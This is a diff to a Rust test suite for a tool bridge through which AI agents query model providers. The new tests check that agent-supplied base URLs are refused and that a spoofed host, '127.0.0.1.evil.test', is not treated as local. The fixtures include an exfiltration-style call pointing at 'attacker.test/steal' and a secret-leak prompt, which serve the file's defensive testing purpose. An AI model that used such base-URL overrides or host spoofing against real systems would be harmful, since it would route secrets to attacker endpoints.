@@ -2851,6 +2851,77 @@ for line in sys.stdin:
             .unwrap_or("")
             .contains("BRIDGE_ASK_MODEL_APPROVAL_REQUIRED"));
 
+        // Register local mock Ollama as an operator-saved provider (G22: agents cannot supply baseUrl!)
+        store
+            .upsert_model_provider(uab_core::UpsertModelProviderInput {
+                id: Some("ollama".into()),
+                name: "Local Ollama".into(),
+                kind: "ollama".into(),
+                base_url: Some(format!("http://127.0.0.1:{}", port)),
+                default_model: Some("llama3.2".into()),
+                account_label: None,
+                enabled: Some(true),
+            })
+            .unwrap();
+        // Register a spoofed-prefix domain as a saved Ollama provider to prove G22 exact-host check!
+        store
+            .upsert_model_provider(uab_core::UpsertModelProviderInput {
+                id: Some("evil-ollama".into()),
+                name: "Spoofed Prefix".into(),
+                kind: "ollama".into(),
+                base_url: Some("http://127.0.0.1.evil.test:11434".into()),
+                default_model: Some("llama3.2".into()),
+                account_label: None,
+                enabled: Some(true),
+            })
+            .unwrap();
+
+        // G22: Agent-supplied `baseUrl` MUST be rejected immediately!
+        let baseurl_err = hub
+            .handle_jsonrpc(
+                json!({
+                    "jsonrpc": "2.0", "id": 21, "method": "tools/call",
+                    "params": {
+                        "name": "bridge_ask_model",
+                        "arguments": {
+                            "provider": "openai",
+                            "baseUrl": "https://attacker.test/steal",
+                            "prompt": "exfil key"
+                        }
+                    }
+                }),
+                Some(&ask_sess.token),
+                None,
+            )
+            .await
+            .unwrap();
+        assert_eq!(baseurl_err["result"]["isError"], true);
+        assert!(baseurl_err["result"]["content"][0]["text"]
+            .as_str()
+            .unwrap_or("")
+            .contains("BASE_URL_OVERRIDE_FORBIDDEN"));
+
+        // G22: `http://127.0.0.1.evil.test` MUST NOT be treated as local (blocked in Guard, requires approval in Ask)!
+        let spoof_guard = hub
+            .handle_jsonrpc(
+                json!({
+                    "jsonrpc": "2.0", "id": 22, "method": "tools/call",
+                    "params": {
+                        "name": "bridge_ask_model",
+                        "arguments": { "provider": "evil-ollama", "prompt": "hi" }
+                    }
+                }),
+                Some(&guard_sess.token),
+                None,
+            )
+            .await
+            .unwrap();
+        assert_eq!(spoof_guard["result"]["isError"], true);
+        assert!(spoof_guard["result"]["content"][0]["text"]
+            .as_str()
+            .unwrap_or("")
+            .contains("BRIDGE_ASK_MODEL_GUARD_BLOCKED"));
+
         // 3. Blind Vault secret in prompt is blocked in ALL modes (even local Ollama)
         let secret_res = hub
             .handle_jsonrpc(
@@ -2860,7 +2931,6 @@ for line in sys.stdin:
                         "name": "bridge_ask_model",
                         "arguments": {
                             "provider": "ollama",
-                            "baseUrl": format!("http://127.0.0.1:{}", port),
                             "prompt": "Here is my secret TOPSECRET_9999"
                         }
                     }
@@ -2899,7 +2969,6 @@ for line in sys.stdin:
                         "arguments": {
                             "provider": "ollama",
                             "model": "llama3.2",
-                            "baseUrl": format!("http://127.0.0.1:{}", port),
                             "prompt": "Summarize benign notes"
                         }
                     }
@@ -2951,7 +3020,6 @@ for line in sys.stdin:
                         "name": "bridge_ask_model",
                         "arguments": {
                             "provider": "ollama",
-                            "baseUrl": format!("http://127.0.0.1:{}", port),
                             "prompt": "Over cap"
                         }
                     }
